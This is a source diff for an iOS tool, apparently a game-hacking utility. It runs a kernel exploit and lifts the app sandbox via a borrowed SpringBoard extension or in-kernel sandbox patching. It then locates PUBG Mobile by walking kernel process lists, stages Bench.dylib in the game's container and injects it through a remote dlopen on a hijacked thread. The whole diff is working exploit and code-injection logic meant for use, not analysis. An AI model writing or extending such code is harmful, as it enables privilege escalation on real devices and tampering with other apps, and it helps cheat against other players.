@@ -26,9 +26,24 @@
 
 #import <sys/mount.h>
 #import <sys/stat.h>
+#import <sys/sysctl.h>
+#import <sys/utsname.h>
 #import <copyfile.h>
 #import <dlfcn.h>
+#import <string.h>
 #import <strings.h>
+#import <mach/mach_time.h>
+
+extern bool gIsPACSupported;
+extern bool gIsA18Above;
+extern uint32_t off_task_task_exc_guard;
+extern uint32_t off_thread_t_tro;
+extern uint32_t off_thread_ast;
+extern uint32_t off_thread_machine_jop_pid;
+extern uint32_t off_thread_machine_rop_pid;
+extern uint32_t off_thread_mach_exc_info_code;
+extern uint32_t off_thread_mach_exc_info_os_reason;
+extern uint32_t off_thread_mach_exc_info_exception_type;
 
 static uint64_t remote_alloc_str(const char *str)
 {
@@ -174,6 +189,7 @@ int escape_sbx_demo2_in_session(void) {
     }
     do_remote_call_stable(100, "free", tokenRemote, 0, 0, 0, 0, 0, 0, 0);
     if (!gotToken) {
+        printf("[SBX] failed to read sandbox token safely\n");
         return -1;
     }
 
@@ -259,7 +275,8 @@ int escape_sbx_demo3(void) {
 //  Flow: kexploit_opa334() → borrow SpringBoard sandbox extension (rw /)
 //        → stage Bench.dylib in PUBG's Documents → remote dlopen in
 //        ShadowTrackerExtra.
-//=====================================================================#import <stdarg.h>
+//=====================================================================
+#import <stdarg.h>
 
 static UITextView *g_bench_log_view = nil;
 
@@ -280,84 +297,359 @@ static void benchl_log(NSString *fmt, ...) {
     });
 }
 
-// Chỉ chứa các bundle ID PUBG thực sự cần thiết
-static NSArray<NSString *> *benchl_pubg_bundles(void) {
-    return @[ @"com.tencent.ig",
-              @"com.vng.pubgmobile",
-              @"vn.com.vng.zingalo" ];
+static NSString *benchl_sysctl_string(const char *name) {
+    size_t size = 0;
+    if (sysctlbyname(name, NULL, &size, NULL, 0) != 0 || size == 0 || size > 1024) {
+        return @"?";
+    }
+    char *buf = calloc(1, size + 1);
+    if (!buf) return @"?";
+    if (sysctlbyname(name, buf, &size, NULL, 0) != 0) {
+        free(buf);
+        return @"?";
+    }
+    buf[size] = '\0';
+    NSString *value = [NSString stringWithUTF8String:buf] ?: @"?";
+    free(buf);
+    return value;
 }
 
-// Tìm container đơn giản: chỉ check ID đã biết, không enumerate hết 259 cái
-static NSString *benchl_find_pubg_container(void) {
+static uint64_t benchl_sysctl_u64(const char *name) {
+    uint64_t value = 0;
+    size_t size = sizeof(value);
+    if (sysctlbyname(name, &value, &size, NULL, 0) != 0) {
+        return 0;
+    }
+    return value;
+}
+
+static NSString *benchl_sha256(NSData *data) {
+    if (data.length == 0) return @"-";
+    // FNV-1a 64-bit fallback fingerprint (no CommonCrypto dependency surprises in this target).
+    uint64_t hash = 1469598103934665603ULL;
+    const uint8_t *bytes = (const uint8_t *)data.bytes;
+    for (NSUInteger i = 0; i < data.length; i++) {
+        hash ^= bytes[i];
+        hash *= 1099511628211ULL;
+    }
+    return [NSString stringWithFormat:@"fnv1a64:%016llx", hash];
+}
+
+static void benchl_log_device_info(void) {
+    struct utsname uts;
+    memset(&uts, 0, sizeof(uts));
+    uname(&uts);
+    NSString *machine = benchl_sysctl_string("hw.machine");
+    uint64_t cpuFamily = benchl_sysctl_u64("hw.cpufamily");
+    NSString *os = [[NSProcessInfo processInfo] operatingSystemVersionString] ?: @"?";
+    benchl_log(@"device uts=%s machine=%@ cpu_family=0x%llx os=%@ PAC=%d A18+=%d",
+               uts.machine, machine, (unsigned long long)cpuFamily, os,
+               gIsPACSupported ? 1 : 0, gIsA18Above ? 1 : 0);
+    benchl_log(@"offsets exc_guard=0x%x tro=0x%x ast=0x%x rop=0x%x jop=0x%x mach_exc(code/os/type)=0x%x/0x%x/0x%x",
+               off_task_task_exc_guard, off_thread_t_tro, off_thread_ast,
+               off_thread_machine_rop_pid, off_thread_machine_jop_pid,
+               off_thread_mach_exc_info_code, off_thread_mach_exc_info_os_reason,
+               off_thread_mach_exc_info_exception_type);
+}
+
+// Chỉ chứa các bundle ID PUBG thực sự cần thiết
+static NSArray<NSString *> *benchl_pubg_bundles(void) {
+    // Uu tien PUBG Mobile VN ban App Store hien tai (vn.vng.pubgmobile),
+    // sau do cac ban/ten bundle khac da tung gap.
+    return @[ @"vn.vng.pubgmobile",
+              @"vn.com.vng.pubgmobile",
+              @"com.tencent.ig",
+              @"vn.com.vng.zingalo",
+              @"com.vng.pubgmobile",
+              @"com.pubg.krmobile",
+              @"com.rekoo.pubgm",
+              @"com.tencent.igce",
+              @"com.tencent.igtw" ];
+}
+
+static uint64_t benchl_find_proc_matching(const char *name);
+
+static NSString *benchl_find_pubg_container(NSString *preferredBundleId) {
     NSString *base = @"/var/mobile/Containers/Data/Application";
     NSArray<NSString *> *wanted = benchl_pubg_bundles();
     NSError *listErr = nil;
     NSArray<NSString *> *dirs = [[NSFileManager defaultManager] contentsOfDirectoryAtPath:base error:&listErr];
     benchl_log(@"containers listed=%lu", (unsigned long)dirs.count);
+    NSMutableDictionary<NSString *, NSString *> *containers = [NSMutableDictionary dictionary];
     for (NSString *d in dirs) {
         NSString *metaPath = [base stringByAppendingPathComponent:
             [d stringByAppendingPathComponent:@".com.apple.mobile_container_manager.metadata.plist"]];
         NSDictionary *meta = [NSDictionary dictionaryWithContentsOfFile:metaPath];
         NSString *ident = meta[@"MCMMetadataIdentifier"];
         if (!ident) continue;
-        // Chỉ match exact ID quen biết
         if ([wanted containsObject:ident]) {
-            benchl_log(@"matched container id=%@", ident);
-            return [base stringByAppendingPathComponent:d];
+            NSString *path = [base stringByAppendingPathComponent:d];
+            if (!containers[ident]) {
+                containers[ident] = path;
+                benchl_log(@"found container id=%@", ident);
+            }
+        }
+    }
+    if (preferredBundleId.length > 0 && containers[preferredBundleId]) {
+        benchl_log(@"matched container id=%@ (preferred)", preferredBundleId);
+        return containers[preferredBundleId];
+    }
+    for (NSString *bid in wanted) {
+        if (containers[bid]) {
+            benchl_log(@"matched container id=%@", bid);
+            return containers[bid];
         }
     }
     benchl_log(@"no PUBG container matched");
     return nil;
 }
 
+// Tim executable thuc te cua PUBG tu Info.plist trong Bundle container.
+// Ten process tren iOS co the khac bundle id / ten hien thi.
+static NSString *benchl_find_pubg_bundle_executable(NSString **outBundleId) {
+    NSString *base = @"/var/containers/Bundle/Application";
+    NSArray<NSString *> *wanted = benchl_pubg_bundles();
+    NSArray<NSString *> *dirs = [[NSFileManager defaultManager] contentsOfDirectoryAtPath:base error:nil];
+    NSMutableDictionary<NSString *, NSString *> *executables = [NSMutableDictionary dictionary];
+    for (NSString *d in dirs) {
+        NSString *dirPath = [base stringByAppendingPathComponent:d];
+        NSArray<NSString *> *entries = [[NSFileManager defaultManager] contentsOfDirectoryAtPath:dirPath error:nil];
+        for (NSString *e in entries) {
+            if (![e hasSuffix:@".app"]) continue;
+            NSString *infoPath = [[dirPath stringByAppendingPathComponent:e] stringByAppendingPathComponent:@"Info.plist"];
+            NSDictionary *info = [NSDictionary dictionaryWithContentsOfFile:infoPath];
+            NSString *bid = info[@"CFBundleIdentifier"];
+            if (![bid isKindOfClass:[NSString class]] || ![wanted containsObject:bid]) continue;
+            id exeObj = info[@"CFBundleExecutable"];
+            if (![exeObj isKindOfClass:[NSString class]] || [(NSString *)exeObj length] == 0) {
+                benchl_log(@"bundle %@ has no CFBundleExecutable", bid);
+                continue;
+            }
+            NSString *exe = (NSString *)exeObj;
+            if (!executables[bid]) {
+                executables[bid] = exe;
+                benchl_log(@"bundle %@ -> executable=%@", bid, exe);
+            }
+        }
+    }
+    if (executables.count == 0) {
+        benchl_log(@"no installed PUBG bundle found");
+        return nil;
+    }
+    // Chon bundle theo thu tu uu tien neu process cua no dang chay.
+    for (NSString *bid in wanted) {
+        NSString *exe = executables[bid];
+        if (!exe) continue;
+        if (benchl_find_proc_matching(exe.UTF8String)) {
+            benchl_log(@"selected running PUBG bundle id=%@ executable=%@", bid, exe);
+            if (outBundleId) *outBundleId = bid;
+            return exe;
+        }
+    }
+    // Khong co process nao song: van chon bundle uu tien cao nhat da cai.
+    for (NSString *bid in wanted) {
+        NSString *exe = executables[bid];
+        if (!exe) continue;
+        benchl_log(@"selected installed PUBG bundle id=%@ executable=%@", bid, exe);
+        if (outBundleId) *outBundleId = bid;
+        return exe;
+    }
+    return nil;
+}
+
+static uint64_t benchl_find_proc_matching(const char *name) {
+    if (!name || !name[0]) return 0;
+    uint64_t proc = proc_find_by_name(name);
+    if (proc) return proc;
+
+    // iOS co the cat ten process trong p_name; so khop theo prefix 15 ky tu.
+    size_t len = strlen(name);
+    size_t prefixLen = len > 15 ? 15 : len;
+    if (prefixLen == 0) return 0;
+    uint64_t start = proc_self();
+    for (int dir = 0; dir < 2; dir++) {
+        uint64_t cur = start;
+        for (int i = 0; i < 4096 && is_kaddr_valid(cur); i++) {
+            char *pn = proc_get_p_name(cur);
+            if (pn && pn[0] && strncasecmp(pn, name, prefixLen) == 0) {
+                benchl_log(@"fuzzy process match: want=%s actual=%s", name, pn);
+                return cur;
+            }
+            uint64_t next = kread64(cur + (dir == 0 ? off_proc_p_list_le_next : off_proc_p_list_le_prev));
+            if (!is_kaddr_valid(next) || next == cur) break;
+            cur = next;
+        }
+    }
+    return 0;
+}
+
+static void benchl_log_pubg_like_processes(const char *hint) {
+    NSMutableSet<NSString *> *seen = [NSMutableSet set];
+    NSString *hintStr = hint ? [NSString stringWithUTF8String:hint].lowercaseString : @"";
+    uint64_t start = proc_self();
+    for (int dir = 0; dir < 2; dir++) {
+        uint64_t cur = start;
+        for (int i = 0; i < 4096 && is_kaddr_valid(cur); i++) {
+            char *pn = proc_get_p_name(cur);
+            if (pn && pn[0]) {
+                NSString *n = [NSString stringWithUTF8String:pn];
+                NSString *l = n.lowercaseString;
+                BOOL match = [l containsString:@"shadow"] || [l containsString:@"pubg"] ||
+                             [l containsString:@"zing"] || [l containsString:@"tracker"] ||
+                             [l containsString:@"extra"] || [l containsString:@"mobile"];
+                if (!match && hintStr.length >= 4) {
+                    match = [l containsString:[hintStr substringToIndex:4]];
+                }
+                if (match && ![seen containsObject:n]) {
+                    [seen addObject:n];
+                    uint32_t pid = kread32(cur + off_proc_p_pid);
+                    benchl_log(@"proc candidate: %@ pid=%u", n, pid);
+                }
+            }
+            uint64_t next = kread64(cur + (dir == 0 ? off_proc_p_list_le_next : off_proc_p_list_le_prev));
+            if (!is_kaddr_valid(next) || next == cur) break;
+            cur = next;
+        }
+    }
+    benchl_log(@"proc candidates found=%lu", (unsigned long)seen.count);
+}
+
 // Mảng tên process PUBG có thể chạy trên iOS 18.5 - thử theo thứ tự
-static NSString *PUBGProcessNames[] = {
-    @"ShadowTrackerExtra",
-    @"PUBGMobile",
-    @"PUBG",
-    @"ShadowTracker"
+static const char *PUBGProcessNames[] = {
+    "ShadowTrackerExtra",
+    "PUBGMobile",
+    "PUBG",
+    "ShadowTracker"
 };
 
-static int benchl_try_attach_processes(void) {
-    int attached = 0;
+static int benchl_try_attach_processes(NSString *bundleExecutable) {
+    NSMutableArray<NSString *> *candidates = [NSMutableArray array];
+    if (bundleExecutable.length > 0) {
+        if (![candidates containsObject:bundleExecutable]) [candidates addObject:bundleExecutable];
+        if (bundleExecutable.length > 16 && ![candidates containsObject:[bundleExecutable substringToIndex:16]])
+            [candidates addObject:[bundleExecutable substringToIndex:16]];
+        if (bundleExecutable.length > 15 && ![candidates containsObject:[bundleExecutable substringToIndex:15]])
+            [candidates addObject:[bundleExecutable substringToIndex:15]];
+    }
     for (int i = 0; i < 4; i++) {
-        if (init_remote_call(PUBGProcessNames[i].UTF8String, false) == 0) {
-            benchl_log(@"attached to process=%@, pid=%d", PUBGProcessNames[i], remote_call_current_pid());
+        NSString *n = [NSString stringWithUTF8String:PUBGProcessNames[i]];
+        if (![candidates containsObject:n]) [candidates addObject:n];
+    }
+
+    int attached = 0;
+    for (NSString *candidate in candidates) {
+        const char *cname = candidate.UTF8String;
+        uint64_t proc = benchl_find_proc_matching(cname);
+        if (!proc) {
+            benchl_log(@"failed to find process=%s", cname);
+            continue;
+        }
+        uint32_t pid = kread32(proc + off_proc_p_pid);
+        uint64_t task = proc_task(proc);
+        uint32_t excGuard = 0;
+        if (is_kaddr_valid(task) && off_task_task_exc_guard) {
+            excGuard = kread32(task + off_task_task_exc_guard);
+        }
+        benchl_log(@"found process=%s pid=%u proc=0x%llx task=0x%llx exc_guard=0x%x",
+                   cname, pid, (unsigned long long)proc, (unsigned long long)task, excGuard);
+        g_RC_targetProcOverride = proc;
+        uint64_t startNs = mach_absolute_time();
+        int initRc = init_remote_call(cname, false);
+        uint64_t endNs = mach_absolute_time();
+        static mach_timebase_info_data_t tb;
+        if (tb.denom == 0) mach_timebase_info(&tb);
+        uint64_t elapsedMs = ((endNs - startNs) * tb.numer / tb.denom) / 1000000ULL;
+        if (initRc == 0) {
+            g_RC_targetProcOverride = 0;
+            benchl_log(@"attached to process=%s, pid=%d (init=%llums)",
+                       cname, remote_call_current_pid(), (unsigned long long)elapsedMs);
             attached = 1;
             break;
         } else {
-            benchl_log(@"failed to attach to process=%@", PUBGProcessNames[i]);
+            RemoteCallInitFailure failure = remote_call_last_init_failure();
+            uint32_t failurePid = remote_call_last_init_failure_pid();
+            const char *failureDesc = remote_call_init_failure_description(failure);
+            const char *lastErr = remote_call_last_error();
+            uint64_t afterProc = benchl_find_proc_matching(cname);
+            uint32_t afterPid = 0;
+            if (afterProc && is_kaddr_valid(afterProc + off_proc_p_pid)) {
+                afterPid = kread32(afterProc + off_proc_p_pid);
+            }
+            g_RC_targetProcOverride = 0;
+            benchl_log(@"failed to attach to process=%s init_rc=%d failure=%u(%s) failure_pid=%u elapsed=%llums after_proc=0x%llx after_pid=%u",
+                       cname, initRc, (unsigned)failure, failureDesc ?: "?", failurePid,
+                       (unsigned long long)elapsedMs, (unsigned long long)afterProc, afterPid);
+            if (lastErr && lastErr[0]) {
+                benchl_log(@"attach last_error: %s", lastErr);
+            }
+            // A failed init can leave stale local RemoteCall state behind.
+            // Drop it before trying the next process name.
+            if (remote_call_has_local_state()) {
+                abandon_remote_call();
+                benchl_log(@"abandoned stale local RemoteCall state after failed attach");
+            }
         }
     }
     if (!attached) {
-        benchl_log(@"PUBG process not running (tried %@, %@, %@, %@)", 
-            PUBGProcessNames[0], PUBGProcessNames[1], PUBGProcessNames[2], PUBGProcessNames[3]);
+        benchl_log(@"PUBG process not running");
+        benchl_log_pubg_like_processes(bundleExecutable ? bundleExecutable.UTF8String : NULL);
     }
     return attached;
 }
 
 static void benchl_flow(void) {
     benchl_log(@"=== BenchL start ===");
+    benchl_log_device_info();
     benchl_log(@"kexploit_opa334 running...");
     int kres = kexploit_opa334();
     benchl_log(@"kexploit_opa334 -> %d", kres);
+    benchl_log_device_info();
     if (kres != 0) {
         benchl_log(@"kexploit failed; abort");
         return;
     }
 
-    // 1) Lift this app's sandbox: ask SpringBoard to issue a read-write "/" token.
-    benchl_log(@"borrow sandbox rw via SpringBoard...");
+    // 1) Lift sandbox. Prefer SpringBoard extension borrow (known safe path on this target).
+    //    Avoid patch_sandbox_ext by default: it mutates sandbox extension structures in-kernel
+    //    and has been observed to leave corrupted state on failure (kernel panic risk).
+    benchl_log(@"lifting sandbox via SpringBoard borrow...");
+    int sbx = -1;
     if (init_remote_call("SpringBoard", false) == 0) {
-        int sbx = escape_sbx_demo2_in_session();
+        sbx = escape_sbx_demo2_in_session();
         benchl_log(@"sandbox_extension -> %d", sbx);
         destroy_remote_call();
     } else {
-        benchl_log(@"SpringBoard remote call failed; continuing anyways");
+        benchl_log(@"SpringBoard remote call failed; trying patch_sandbox_ext as last resort...");
+        sbx = patch_sandbox_ext();
+        if (sbx != 0 || check_sandbox_var_rw() != 0) {
+            benchl_log(@"patch_sandbox_ext failed (%d); continuing anyways", sbx);
+        } else {
+            benchl_log(@"sandbox lifted via patch_sandbox_ext");
+        }
     }
 
-    // 2) Stage Bench.dylib inside the game's own container.
-    NSString *home = benchl_find_pubg_container();
+    // 2) Find real PUBG process executable from its bundle Info.plist.
+    //    Prefer the installed bundle whose process is currently running.
+    NSString *pubgBundleId = nil;
+    NSString *pubgExecutable = benchl_find_pubg_bundle_executable(&pubgBundleId);
+    if (pubgBundleId.length > 0) {
+        benchl_log(@"PUBG bundle id=%@", pubgBundleId);
+    }
+    if (pubgExecutable.length > 0) {
+        uint64_t beforeProc = benchl_find_proc_matching(pubgExecutable.UTF8String);
+        if (beforeProc) {
+            char pname[33] = {0};
+            strlcpy(pname, proc_get_p_name(beforeProc), sizeof(pname));
+            benchl_log(@"PUBG alive before stage: %s pid=%u", pname, kread32(beforeProc + off_proc_p_pid));
+        } else {
+            benchl_log(@"PUBG not alive before stage (executable=%@)", pubgExecutable);
+        }
+    } else {
+        benchl_log(@"could not resolve PUBG bundle executable from Info.plist");
+    }
+
+    // 3) Stage Bench.dylib inside the game's own container.
+    NSString *home = benchl_find_pubg_container(pubgBundleId);
     if (!home) {
         benchl_log(@"PUBG container not found");
         return;
@@ -368,6 +660,7 @@ static void benchl_flow(void) {
         benchl_log(@"missing Bench.dylib in bundle (%@)", src);
         return;
     }
+    benchl_log(@"local dylib path=%@ bytes=%lu hash=%@", src, (unsigned long)dylib.length, benchl_sha256(dylib));
     NSString *stageDir = [home stringByAppendingPathComponent:@"Documents/.benchl"];
     NSError *err = nil;
     [[NSFileManager defaultManager] createDirectoryAtPath:stageDir
@@ -377,14 +670,27 @@ static void benchl_flow(void) {
     NSString *dst = [stageDir stringByAppendingPathComponent:@"Bench.dylib"];
     err = nil;
     BOOL wrote = [dylib writeToFile:dst options:NSDataWritingAtomic error:&err];
-    benchl_log(@"stage dylib (%lu bytes) -> %@ (%@)", (unsigned long)dylib.length,
-               wrote ? @"ok" : @"FAIL", err ? err.localizedDescription : @"-");
+    benchl_log(@"stage dylib (%lu bytes) -> %@ path=%@ err=%@ hash=%@",
+               (unsigned long)dylib.length,
+               wrote ? @"ok" : @"FAIL",
+               dst,
+               err ? err.localizedDescription : @"-",
+               benchl_sha256(dylib));
     if (!wrote) return;
+    NSDictionary<NSFileAttributeKey, id> *attrs = [[NSFileManager defaultManager] attributesOfItemAtPath:dst error:nil];
+    NSNumber *diskSize = attrs[NSFileSize];
+    if (diskSize) {
+        NSData *diskData = [NSData dataWithContentsOfFile:dst];
+        benchl_log(@"staged on-disk bytes=%llu hash=%@ readable=%@",
+                   (unsigned long long)diskSize.unsignedLongLongValue,
+                   benchl_sha256(diskData),
+                   diskData ? @"yes" : @"no");
+    }
 
     // 4) Remote dlopen inside the stock PUBG process.
     // Thử attach qua nhiều tên process có thể chạy trên iOS 18.5
-    if (!benchl_try_attach_processes()) {
-        benchl_log(@"PUBG process not running");
+    if (!benchl_try_attach_processes(pubgExecutable)) {
+        benchl_log(@"PUBG process not running; abort");
         return;
     }
     benchl_log(@"remote call live in pid=%d", remote_call_current_pid());
@@ -395,9 +701,9 @@ static void benchl_flow(void) {
         destroy_remote_call();
         return;
     }
-    // RTLD_LAZY (1 on Darwin) so symbols bind on demand, never eagerly.
-    uint64_t handle = do_remote_call_stable(30, "dlopen", pathMem, (uint64_t)RTLD_LAZY, 0, 0, 0, 0, 0, 0);
-    benchl_log(@"remote dlopen -> 0x%llx", handle);
+    // RTLD_LAZY is 0x1 on Darwin, not 0. Passing 0 is not a valid RTLD flag.
+    uint64_t handle = do_remote_call_stable(30, "dlopen", pathMem, RTLD_LAZY, 0, 0, 0, 0, 0, 0);
+    benchl_log(@"remote dlopen (RTLD_LAZY=0x%x) -> 0x%llx", RTLD_LAZY, handle);
     if (handle) {
         do_remote_call_stable(5, "free", pathMem, 0, 0, 0, 0, 0, 0, 0);
         benchl_log(@"Bench.dylib loaded inside PUBG");
@@ -411,8 +717,11 @@ static void benchl_flow(void) {
         }
         do_remote_call_stable(5, "free", pathMem, 0, 0, 0, 0, 0, 0, 0);
     }
-    // Detach the hijacked thread as soon as dlopen returns; a live remote
-    // call session inside the game is not needed after this point.
+
+    // Always tear the RemoteCall session down once we are done with it.
+    // Otherwise the synthetic trojan thread, its exception ports on PUBG
+    // threads, and g_RC_trojanMem stay behind in the game process and can
+    // crash PUBG later (e.g. when Cyanide is suspended or killed).
     destroy_remote_call();
     benchl_log(@"=== flow end ===");
 }
